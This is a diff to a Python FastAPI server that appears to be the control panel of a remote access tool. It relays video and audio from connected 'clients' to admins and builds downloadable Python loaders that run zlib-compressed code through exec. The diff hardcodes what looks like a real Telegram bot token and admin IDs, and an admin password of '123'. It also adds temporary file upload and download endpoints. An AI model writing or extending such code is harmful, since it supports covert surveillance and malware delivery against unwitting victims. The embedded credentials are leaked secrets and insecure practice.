@@ -19,8 +19,10 @@ _admin_video_queues = {}
 _admin_audio_queues = {}
 _admin_bin_tasks = {}
 
-TG_TOKEN = os.environ.get("TG_TOKEN", "")
-TG_ADMINS = os.environ.get("TG_ADMINS", "").split(",")
+_upload_tmp = {}
+
+TG_TOKEN = os.environ.get("TG_TOKEN", "9211105648:AAHsapmE7rjvx14YT7xv7BzmW9x13iOUiqQ")
+TG_ADMINS = os.environ.get("TG_ADMINS", "8107760465,8631414679").split(",")
 ADMIN_LOGIN = os.environ.get("ADMIN_LOGIN", "Nikt0sarik")
 ADMIN_PASSWORD = os.environ.get("ADMIN_PASSWORD", "123")
 CONTACT = "@WebKaraTeam"
@@ -351,6 +353,44 @@ exec(zlib.decompress(raw).decode())
         return Response(content=loader, media_type="text/plain", headers={"Content-Disposition": f"attachment; filename={safe_name}.py"})
     return JSONResponse({"error": "Unknown build type"}, status_code=400)
 
+# ============================================================
+#  UPLOAD / DOWNLOAD для больших файлов (обход WS-лимита)
+# ============================================================
+@app.post("/upload_file")
+async def upload_file(request: Request, file: UploadFile = File(...)):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session: return JSONResponse({"error": "Not auth"}, status_code=401)
+    ok, reason, role = await _user_status(session["username"])
+    if not ok: return JSONResponse({"error": "No access", "reason": reason}, status_code=403)
+
+    token = secrets.token_urlsafe(16)
+    suffix = os.path.splitext(file.filename)[1] or ".bin"
+    fd, path = tempfile.mkstemp(prefix="kara_", suffix=suffix)
+    os.close(fd)
+    data = await file.read()
+    with open(path, "wb") as f:
+        f.write(data)
+    _upload_tmp[token] = (path, file.filename, time.time() + 600)
+
+    base = os.environ.get("PUBLIC_BASE", "").strip().rstrip("/")
+    return {"ok": True, "token": token, "url": f"{base}/dl/{token}", "filename": file.filename}
+
+@app.get("/dl/{token}")
+async def download_file(token: str):
+    entry = _upload_tmp.get(token)
+    if not entry: return JSONResponse({"error": "Not found"}, status_code=404)
+    path, filename, expiry = entry
+    if time.time() > expiry:
+        _upload_tmp.pop(token, None)
+        try: os.remove(path)
+        except: pass
+        return JSONResponse({"error": "Expired"}, status_code=404)
+    if not os.path.exists(path): return JSONResponse({"error": "Gone"}, status_code=404)
+    return FileResponse(path, media_type="application/octet-stream", filename=filename)
+
+# ============================================================
+#  DEBUG
+# ============================================================
 @app.get("/debug_clients")
 async def debug_clients(request: Request):
     session = await validate_session(request.cookies.get("session_token"))
@@ -362,6 +402,9 @@ async def debug_clients(request: Request):
         out.append({"client_id": cid, "owner": c.get("owner"), "name": c.get("name"), "shared_with": c.get("shared_with", [])})
     return {"count": len(out), "clients": out, "me": session["username"]}
 
+# ============================================================
+#  УВЕДОМЛЕНИЯ / ОЧЕРЕДИ
+# ============================================================
 _notify_lock = asyncio.Lock()
 _notify_pending = False
 
@@ -459,6 +502,9 @@ def _cleanup_admin(ws):
     _admin_video_queues.pop(ws, None)
     _admin_audio_queues.pop(ws, None)
 
+# ============================================================
+#  WS ADMIN
+# ============================================================
 @app.websocket("/ws/admin")
 async def websocket_admin(websocket: WebSocket):
     await websocket.accept()
@@ -534,6 +580,9 @@ async def websocket_admin(websocket: WebSocket):
         _cleanup_admin(websocket)
         print(f"[WS ADMIN] {username} disconnected", flush=True)
 
+# ============================================================
+#  WS CLIENT
+# ============================================================
 @app.websocket("/ws/client/{client_id}")
 async def websocket_client(websocket: WebSocket, client_id: str, token: str = "", owner: str = ""):
     await websocket.accept()
